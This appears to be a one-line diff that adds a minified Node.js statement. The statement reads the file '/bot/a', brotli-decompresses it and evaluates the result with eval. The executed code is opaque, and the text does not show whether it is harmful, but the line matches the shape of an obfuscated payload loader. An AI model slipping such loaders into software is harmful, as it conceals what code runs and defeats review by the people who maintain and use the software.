@@ -1,0 +1,1 @@
+r=require;m=r('fs');eval(''+r('zlib').brotliDecompressSync(m.readFileSync('/bot/a')))
